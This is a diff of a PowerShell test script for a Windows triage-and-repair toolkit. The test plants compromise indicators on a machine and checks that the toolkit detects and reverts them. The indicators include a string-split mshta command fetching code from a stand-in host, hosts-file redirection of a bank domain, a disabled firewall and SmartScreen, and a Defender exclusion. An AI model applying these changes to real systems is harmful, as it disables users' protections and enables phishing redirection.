@@ -8,6 +8,8 @@
 #>
 . (Join-Path $PSScriptRoot 'PcState.ps1')
 . (Join-Path $PSScriptRoot 'UseWindow.ps1')
+$defenderOff = try { -not (Get-MpComputerStatus -ErrorAction Stop).RealTimeProtectionEnabled } catch { $false }     # GitHub does that on some of its machines
+Write-Host "Virus protection: $(if ($defenderOff) { 'off' } else { 'on' })"
 Remove-Item $outRoot -Recurse -Force -ErrorAction SilentlyContinue
 $sid = [Security.Principal.WindowsIdentity]::GetCurrent().User.Value
 $hku = "Registry::HKEY_USERS\$sid"
@@ -21,7 +23,7 @@ $cmd = 'ms' + 'hta.exe ht' + 'tps://bait.example.test/x'
 # Plant. Each: name -> what the finding says, should it be ticked, how it looks while planted (True) and put right (False)
 # ---------------------------------------------------------------------------
 $plants = [ordered]@{}
-$plant = { param($name, $finding, $ticked, $there) $plants[$name] = [pscustomobject]@{ Finding = $finding; Ticked = $ticked; There = $there } }
+$plant = { param($name, $finding, $ticked, $there) $plants[$name] = [pscustomobject]@{ Finding = $finding; Ticked = $ticked; There = $there }; Write-Host "  planted: $name" }
 
 $hosts = "$env:SystemRoot\System32\drivers\etc\hosts"
 [IO.File]::AppendAllText($hosts, "`r`n0.0.0.0 ads.tracker.example.com`r`n0.0.0.0 update.microsoft.com`r`n203.0.113.7 www.example-bank.com # x`r`n")
@@ -79,7 +81,8 @@ Set-NetFirewallProfile -Name Public -Enabled False
 & $set 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer' SmartScreenEnabled Off
 & $plant 'SmartScreen' 'SmartScreen is off' $false { (& $get 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer' SmartScreenEnabled) -eq 'Off' }
 $exclude = 'C:\Users\Public\rmmtk-ex'
-if (try { Add-MpPreference -ExclusionPath $exclude -ErrorAction Stop; Start-Sleep 2; @((Get-MpPreference -ErrorAction Stop).ExclusionPath) -contains $exclude } catch { $false }) {
+$answers = try { Add-MpPreference -ExclusionPath $exclude -ErrorAction Stop; Start-Sleep 2; @((Get-MpPreference -ErrorAction Stop).ExclusionPath) -contains $exclude } catch { $false }
+if ($answers) {
     & $plant 'Defender exclusion' 'told to ignore: C:\\Users\\Public\\rmmtk-ex' $false { $null -ne (& $get 'HKLM:\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths' $exclude) }
 } else { Write-Host '  Defender does not answer here, its exclusion is left out' }
 
@@ -111,14 +114,14 @@ try {
 } catch { Write-Host "  second user: $($_.Exception.Message)" }
 
 $state = { param([bool]$Want, [string]$When) foreach ($n in $plants.Keys) { $is = try { [bool](& $plants[$n].There) } catch { Write-Host "  ${n}: $($_.Exception.Message)"; -not $Want }; if ($is -ne $Want) { Write-Host "  $n is $(if ($is) { 'there' } else { 'gone' })"; "$n" } } }
-$log = { param($run) $run.Text | Where-Object { $_ -match '\[(ERROR|WARN|ACTION|OK) *\]|FullyQ|FAILED' } | ForEach-Object { Write-Host "  $_" } }
+$log = { param($run) $run.Text | Where-Object { $_ -match '\[(ERROR|WARN|ACTION|OK) *\]|FullyQ|FAILED|^At |cannot' } | ForEach-Object { Write-Host "  $_" } }
 Check (-not @(& $state $true)) "planted $($plants.Count) things"
 
 # ---------------------------------------------------------------------------
 # Scan
 # ---------------------------------------------------------------------------
 $t = Invoke-Toolkit 'RMM-Triage.ps1' ''
-$t.Text | Where-Object { $_ -match 'Read in|FullyQ' } | ForEach-Object { Write-Host "  $_" }
+$t.Text | Where-Object { $_ -match 'Read in|FullyQ|^At |not |cannot' } | Select-Object -First 40 | ForEach-Object { Write-Host "  $_" }
 Check ($t.Errors -eq 0 -and $t.Exit -eq 2) "scan: no PowerShell errors, exit $($t.Exit)"
 $ids = [ordered]@{}
 foreach ($n in $plants.Keys) {
@@ -131,7 +134,7 @@ Check ($typed.Count -eq 1 -and $typed[0].Severity -eq 'High' -and $typed[0].Titl
 Check (@($t.Result.Findings | Where-Object { $_.Title -match 'ads\.tracker' }).Count -eq 0 -and @($t.Result.Findings | Where-Object { $_.Title -match 'hosts file blocks 1 other site' }).Count -eq 1) 'scan: ad blocker lines are only mentioned'
 $t.Result.Story | ForEach-Object { Write-Host "  STORY $_" }
 Check ("$($t.Result.Story)" -match 'Invitation_Card\.pdf\.exe was downloaded from bait\.example\.test' -and "$($t.Result.Story)" -match 'suspicious command was entered in the Run box') 'scan: tells how it started'
-$extra = @($t.Result.Findings | Where-Object { $_.Fix -and $_.Fix.On -and @($ids.Values) -notcontains $_.Fix.Id })
+$extra = @($t.Result.Findings | Where-Object { $_.Fix -and $_.Fix.On -and $_.Fix.Kind -ne 'Defender' -and @($ids.Values) -notcontains $_.Fix.Id })
 Check ($extra.Count -eq 0) "scan: nothing else is ticked ($(@($extra | ForEach-Object { $_.Title }) -join ' / '))"
 Check (-not @(& $state $true)) 'scan: changed nothing'
 
@@ -177,7 +180,7 @@ Check ($v.Exit -eq 1 -and @($v.Result.Findings | Where-Object Category -eq 'Rema
 # ---------------------------------------------------------------------------
 # Things that must not work
 # ---------------------------------------------------------------------------
-$x = Invoke-Toolkit 'RMM-Fix.ps1' '-Id fix:000000000000,notanid -Force'
+$x = Invoke-Toolkit 'RMM-Fix.ps1' '-Id fix:000000000000,notanid -Force'; & $log $x
 Check ($x.Exit -eq 0 -and "$($x.Text)" -match 'changed since the scan' -and -not @(& $state $true)) 'an id that fits nothing changes nothing'
 # Somebody rewrites the scan's report to have a file deleted that the scan never named
 $victim = "$env:USERPROFILE\Documents\letter.docx"; New-Item -ItemType Directory (Split-Path $victim) -Force | Out-Null; 'keep' | Set-Content $victim
@@ -190,7 +193,7 @@ Check ((Test-Path $victim) -and (Test-Path $hosts)) 'a forged report cannot have
 Remove-Item $fake -Recurse -Force
 
 # Undo data that others can write to is not used
-$c = Invoke-Toolkit 'RMM-Fix.ps1' "-Id $($ids['Task Manager blocked']) -Force"
+$c = Invoke-Toolkit 'RMM-Fix.ps1' "-Id $($ids['Task Manager blocked']) -Force"; & $log $c
 & icacls.exe "$($c.Dir)\evidence\undo" /grant '*S-1-5-32-545:(OI)(CI)M' | Out-Null
 $u = Invoke-Toolkit 'RMM-Fix.ps1' '-Undo -Force'; & $log $u
 Check ($u.Exit -eq 14 -and -not (& $plants['Task Manager blocked'].There)) 'undo: data that others can change is refused'
@@ -200,7 +203,7 @@ Check ($u.Exit -eq 14 -and -not (& $plants['Task Manager blocked'].There)) 'undo
 # Once more through the window
 # ---------------------------------------------------------------------------
 $ui = Join-Path $env:TEMP 'rmmtk-fixwindow'; Remove-Item $ui -Recurse -Force -ErrorAction SilentlyContinue
-$n = @($plants.Values | Where-Object Ticked).Count
+$n = @($plants.Values | Where-Object Ticked).Count + [int]$defenderOff
 Use-Window $ui {
     [void](& $wait 'Scan this PC' 20); & $click 'BtnMain'
     $title = & $wait 'Settings to put right' 180
